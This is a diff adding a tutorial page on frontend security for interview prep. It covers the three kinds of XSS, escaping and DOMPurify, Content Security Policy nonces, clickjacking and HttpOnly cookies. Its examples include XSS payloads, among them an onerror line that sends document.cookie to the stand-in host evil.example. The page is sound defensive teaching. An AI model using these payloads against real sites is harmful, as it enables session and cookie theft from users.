@@ -1,0 +1,180 @@
+---
+title: "Frontend Security: XSS, CSP and Clickjacking"
+description: "How attackers run code in your page, and how to stop them."
+icon: ShieldCheck
+---
+
+## The idea
+
+At a café, you write your name on the order board and the barista reads it out. Now imagine someone writes: "Sam. Also, open the till and hand me the cash." A good barista reads it out as a **name**. A careless one **follows it as an instruction**.
+
+That's **XSS** (cross-site scripting): an attacker gets text onto your page that the browser **runs as code** instead of showing as text. Their script then runs on your site, in someone else's browser, and can do anything that user can: read the page, send requests as them, show a fake login form.
+
+The second attack here is **clickjacking**: your real page is loaded invisibly under a fake button, so the user clicks something they can't see.
+
+Interviews ask about these because frontend code decides how user text gets onto the page. Expect: the three kinds of XSS, how to stop it, what a Content Security Policy is, and how all this relates to CSRF, CORS and cookies.
+
+## How it works
+
+### XSS: three kinds
+
+All three end the same way: the attacker's script runs on your page. They differ in **where the script comes from**.
+
+| Kind | Where the bad script comes from | Who puts it into the page |
+| --- | --- | --- |
+| **Stored** | Saved in your **database**, like a comment or a profile name | Your server, for **everyone** who views it |
+| **Reflected** | A **link** the attacker sends to the victim | Your server copies it from the URL into the HTML |
+| **DOM-based** | A **link** the attacker sends to the victim | **Your own frontend JavaScript** copies it into the page |
+
+```mermaid
+flowchart LR
+  A["Attacker posts a comment<br/>with a hidden script"]:::external --> S["Your server"]:::service --> D["Database"]:::db
+  D --> S2["Your server sends<br/>the comments page"]:::service --> V["Every reader's browser<br/>runs the script"]:::client
+```
+
+**Stored:** someone posts this as a comment on a shop's product page. If the page shows comments as raw HTML, the image fails to load, `onerror` runs, and every reader's cookies (the ones not marked `HttpOnly`, more below) go to the attacker:
+
+```html
+<img src="x" onerror="fetch('https://evil.example/steal?c=' + document.cookie)">
+```
+
+**Reflected:** a search page shows "Results for ..." with whatever is in the URL. The attacker sends a victim this link:
+
+```html
+<!-- Link: https://shop.example/search?q=<script>stealCookies()</script> -->
+<!-- The server copies q into the HTML it sends back: -->
+<p>Results for <script>stealCookies()</script></p>
+```
+
+**DOM-based:** the server isn't involved. Your own code reads the URL and writes it into the page:
+
+```js
+// https://app.example/#Sam shows "Welcome, Sam"
+const greeting = document.querySelector("#greeting");
+const name = decodeURIComponent(location.hash.slice(1));
+greeting.innerHTML = "Welcome, " + name; // DANGER
+
+// https://app.example/#<img src=x onerror=alert(1)> runs the attacker's code
+```
+
+### The fix: treat user text as text
+
+The rule: anything a user (or a URL) gave you is **data**, never code.
+
+1. **Escape output.** Turn special characters into harmless text before putting them in HTML: `<` becomes `&lt;`. The browser then **shows** `<script>` instead of running it. Server template engines do this for you.
+2. **Use `textContent`, not `innerHTML`,** when you put text into the page with JavaScript:
+
+```js
+greeting.textContent = "Welcome, " + name; // shows the text exactly, never runs it
+```
+
+3. **Frameworks escape by default.** In React, `<p>{comment.text}</p>` is safe: React shows it as text. The exception is **`dangerouslySetInnerHTML`**, which inserts raw HTML. See [JSX](../../react/react-basics/jsx.mdx).
+4. **Sanitize HTML you must render**, like posts from a rich text editor. A sanitizer such as **DOMPurify** removes scripts and `on...` attributes and keeps the safe tags:
+
+```js
+import DOMPurify from "dompurify";
+
+const post = document.querySelector("#post");
+const dirty = '<b>Hi!</b><img src="x" onerror="alert(1)">';
+const clean = DOMPurify.sanitize(dirty);
+console.log(clean); // '<b>Hi!</b><img src="x">'
+post.innerHTML = clean;
+```
+
+That `import` line works with a bundler (a build tool such as Vite). In a plain page, import it from a CDN address (a public link to the library) inside `<script type="module">`.
+
+| Unsafe | Safe |
+| --- | --- |
+| `el.innerHTML = userText` | `el.textContent = userText` |
+| `<div dangerouslySetInnerHTML={{ __html: userText }} />` | `<div>{userText}</div>` |
+| Rendering HTML from users as is | `DOMPurify.sanitize(html)` first |
+
+More on `innerHTML` vs `textContent` in [The DOM](../dom-and-events/dom.mdx).
+
+### Content Security Policy: a second wall
+
+Escaping is the main defense. A **Content Security Policy (CSP)** is the backup: a **response header** (an extra line the server sends along with the page) that tells the browser **which scripts are allowed to run**. If a bad script still gets into the page, the browser refuses to run it.
+
+```http
+Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-4f9a1c'; frame-ancestors 'none'
+```
+
+| Directive | Meaning |
+| --- | --- |
+| `default-src 'self'` | Images, styles, fonts and so on load only from my own site, unless another rule says otherwise |
+| `script-src 'self' 'nonce-4f9a1c'` | Scripts only from my own site, or inline scripts (written right in the HTML) carrying this **nonce** (a one-time code, explained below). Other inline scripts and `onclick="..."` attributes are **blocked** |
+| `frame-ancestors 'none'` | No site may show my page in a frame (see clickjacking, below) |
+
+A **nonce** ("number used once") is a random value the server makes **fresh for every response**. It puts it in the header and on its own `<script>` tags. An attacker can't guess it, so their injected script doesn't run:
+
+```html
+<script nonce="4f9a1c">startApp();</script>  <!-- runs: the nonce matches -->
+<script>stealCookies();</script>             <!-- blocked: no nonce -->
+```
+
+To try a policy without breaking the site, send it as `Content-Security-Policy-Report-Only` first: the browser only **reports** what it would have blocked.
+
+### Clickjacking and frame-ancestors
+
+The attacker's page loads your page in an **invisible `<iframe>`** (a frame that shows one page inside another). On top, they draw a fake "Claim your prize" button exactly where your real "Delete account" button is. The user is logged in to your site, clicks the prize, and actually clicks Delete.
+
+The fix is to tell the browser who may put your page in a frame:
+
+```http
+Content-Security-Policy: frame-ancestors 'none'
+```
+
+Use `'none'` for no one, or `'self'` to allow only your own pages. The older header, **`X-Frame-Options: DENY`** (or `SAMEORIGIN`), does the same job and is still sent by many sites for old browsers. Both must be real HTTP headers: neither works in a `<meta>` tag.
+
+### Where CSRF and CORS fit
+
+These three get mixed up in interviews, so keep them apart:
+
+| | What the attacker does | Main defense |
+| --- | --- | --- |
+| **XSS** | Runs their script **inside** your site | Escape output, sanitize HTML, CSP |
+| **CSRF** | From **their** site, makes the browser send a request to yours, with your cookies attached. They can't read the answer | `SameSite` cookies, CSRF tokens |
+| **CORS** | Not an attack. It's how **your server lets** other sites' JavaScript read its responses | Allow only the sites you trust |
+
+XSS is the worst of the three: a script running on your own page counts as your own site, so it can read CSRF tokens and make any request. Both CSRF and CORS are taught in [CSRF and CORS](../../system-design/reliability-security/csrf-cors.mdx).
+
+### HttpOnly cookies: limit the damage
+
+If the session lives in `localStorage`, any script on the page, including an injected one, can read it and send it away. A cookie marked **`HttpOnly`** can't be read by JavaScript at all:
+
+```http
+Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Lax
+```
+
+This **limits** the damage of XSS, it doesn't **stop** it: the injected script can't steal the cookie, but it can still send requests from the page, and the browser attaches the cookie. See [Cookies, Sessions and JWT](../../system-design/foundations/cookies-sessions-jwt.mdx#cookies) and [Browser Storage](../../javascript/json-storage/browser-storage.mdx).
+
+## Common mistakes
+
+- **"React makes my app safe from XSS."** It escapes text in `{}`. But `dangerouslySetInnerHTML` and direct DOM code like `el.innerHTML = ...` are still holes.
+- **"`innerHTML` is safe because it doesn't run `<script>` tags."** It's true that inserted `<script>` tags don't run. But `<img src=x onerror=...>` does.
+- **"Escaping covers links too."** A user's link can be `javascript:stealCookies()`, which runs when clicked. Allow only `https:` (and `http:`) links.
+- **"I'll strip `<script>` with a regex."** There are hundreds of ways to sneak in code: `onerror`, `onload`, `<svg>`... Use a real sanitizer like DOMPurify.
+- **"CSP replaces escaping."** It's a second wall. And a policy with `'unsafe-inline'` lets inline scripts run, so it protects very little.
+- **"HttpOnly stops XSS."** It stops **cookie theft**. The script can still act as the user from inside the page.
+- **"CORS protects my users."** CORS **loosens** the browser's same-origin rule (a page may only read responses from its own site). It doesn't stop XSS or CSRF.
+
+## In the interview
+
+> "XSS is when an attacker gets their JavaScript to run on my site, in another user's browser. Stored XSS is saved in the database, like a comment, and hits everyone who views it. Reflected XSS comes in a link, and the server copies it into the page. DOM-based XSS also comes in a link, but my own frontend code puts it into the page, for example with `innerHTML`. The main fix is to treat user data as text: escape it, use `textContent`, rely on React's escaping, avoid `dangerouslySetInnerHTML`, and sanitize any HTML I must render with DOMPurify. As a second layer I'd add a Content Security Policy with nonces, so injected scripts don't run, and keep the session in an `HttpOnly` cookie so a script can't steal it. For clickjacking, I'd send `frame-ancestors 'none'`."
+
+**Likely follow-up:** "What's the difference between XSS and CSRF?"
+
+**Answer:** "In XSS the attacker's code runs inside my site, so it can do anything the user can, and even read the answers. In CSRF the attacker's code stays on their own site and only tricks the browser into sending one request to mine with the cookies attached, without seeing the answer. SameSite cookies and CSRF tokens stop CSRF, but XSS defeats CSRF tokens, because a script on my page can read them."
+
+**Likely follow-up:** "How does a CSP nonce work?"
+
+**Answer:** "For every response the server makes a new random value. It puts it in the header, `script-src 'nonce-...'`, and on its own script tags, `<script nonce="...">`. The browser only runs scripts whose nonce matches. An injected script can't know this response's value, so it's blocked."
+
+<Callout title="Remember this" type="success">
+  - **XSS** = the attacker's script runs **on your site**. **Stored** (database), **reflected** (server copies it from a link), **DOM-based** (your JS copies it from a link).
+  - Treat user text as **text**: **escape output**, use **`textContent`**, not `innerHTML`.
+  - React escapes `{}` by default. **`dangerouslySetInnerHTML`** is the hole. **Sanitize** HTML with **DOMPurify**.
+  - **CSP** is the second wall: only allowed scripts run. **Nonces** = a fresh random value per response.
+  - **Clickjacking:** your page in an invisible frame. Fix: **`frame-ancestors 'none'`** (older: `X-Frame-Options: DENY`).
+  - **HttpOnly** cookies stop **cookie theft**, not XSS itself. **CSRF** and **CORS** are different problems.
+</Callout>
